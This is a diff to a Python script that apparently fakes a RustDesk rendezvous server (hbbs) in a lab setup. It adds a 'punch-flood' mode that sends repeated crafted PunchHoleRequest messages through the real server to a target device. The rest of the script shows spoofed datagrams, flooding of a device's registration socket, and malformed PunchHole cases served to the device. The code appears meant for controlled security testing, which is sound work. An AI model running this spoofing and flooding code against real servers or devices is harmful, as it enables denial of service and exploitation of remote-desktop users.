@@ -2,9 +2,11 @@
 """Usage: python3 -I fake-hbbs.py spoof <device-ip> <device-port> <uuid-mismatch|punch-hole> [<viewer-ip>]
        python3 -I fake-hbbs.py flood <device-ip> <device-port> <count> <viewer-ip>
        python3 -I fake-hbbs.py serve <a|b|c|d|e|f|g|h|i|j> <viewer-ip> <relay-ip> <device-ip> <seconds>
+       python3 -I fake-hbbs.py punch-flood <hbbs-ip> <device-id> <hbbs-key> <count>
 
 spoof: sends ONE crafted RendezvousMessage datagram from this host (the viewer VM, never hbbs) to the device's registration socket.
 flood: sends <count> datagrams (junk, a UUID_MISMATCH and a PunchHole in turn, each from this host) to the device's registration socket.
+punch-flood: sends <count> PunchHoleRequest messages, one TCP connection each, for <device-id> to the REAL hbbs 21116 from this host (the viewer VM), which forwards a PunchHole to the device for each; prints the count only.
 serve: stands in for hbbs on UDP and TCP 21116 of the relay VM (the real hbbs stopped) for at most <seconds>: acknowledges RegisterPeer (request_pk) and
 RegisterPk (OK), then sends ONE crafted message to the device (the source address <device-ip> only: the viewer VM registers too) after its first RegisterPk, and prints the top-level field numbers of every message the device
 sends back, never a value. Cases: a PunchHole (asymmetric, no udp port, no offer), b PunchHole with a v6 address, c PunchHole with an offer that does not
@@ -33,6 +35,8 @@ MAX_DATAGRAM = 65535
 POLL_SECONDS = 1
 MAX_TCP_CLIENTS = 16
 MAX_FRAME = 65536
+MAX_ONE_BYTE_FRAME = 64
+CONNECT_SECONDS = 5
 V6_VIEWER = "2001:db8::2"
 UUID_TEXT = "6f1d2c3a-5b4e-4f60-8a7b-9c0d1e2f3a4b"
 NO_OFFER = "no-offer-here"
@@ -132,6 +136,35 @@ def served_message(case, viewer, relay):
     host = viewer if case == "f" else relay
     body = field_bytes(2, UUID_TEXT.encode()) + field_bytes(3, mangle_v4(viewer, PEER_PORT)) + field_bytes(4, f"{host}:{RELAY_PORT}".encode())
     return field_bytes(18, body + field_varint(5, 1))
+
+
+def punch_hole_request(device_id, key):
+    body = field_bytes(1, device_id.encode()) + field_varint(2, ASYMMETRIC) + field_bytes(3, key.encode())
+    return field_bytes(8, body)
+
+
+def frame(payload):
+    if len(payload) < MAX_ONE_BYTE_FRAME:
+        return bytes([len(payload) << 2]) + payload
+    return ((len(payload) << 2) | 1).to_bytes(2, "little") + payload
+
+
+def punch_flood(argv):
+    hbbs, device_id, key, count = argv[2], argv[3], argv[4], int(argv[5])
+    if not 0 < count <= MAX_FLOOD:
+        sys.stderr.write("count out of range\n")
+        return 2
+    framed = frame(punch_hole_request(device_id, key))
+    sent = 0
+    for _ in range(count):
+        try:
+            with socket.create_connection((hbbs, HBBS_PORT), timeout=POLL_SECONDS * CONNECT_SECONDS) as sock:
+                sock.sendall(framed)
+            sent += 1
+        except OSError:
+            sys.stderr.write("connection to hbbs failed\n")
+    sys.stdout.write(f"sent {sent} of {count} punch hole requests\n")
+    return 0
 
 
 def frame_payload(buffer):
@@ -239,6 +272,8 @@ def main(argv):
         return spoof(argv)
     if len(argv) == 6 and argv[1] == "flood":
         return flood(argv)
+    if len(argv) == 6 and argv[1] == "punch-flood":
+        return punch_flood(argv)
     if len(argv) == 7 and argv[1] == "serve" and argv[2] in "abcdefghij" and len(argv[2]) == 1 and 0 < int(argv[6]) <= MAX_SECONDS:
         return serve(argv[2], argv[3], argv[4], argv[5], int(argv[6]))
     sys.stderr.write(USAGE + "\n")
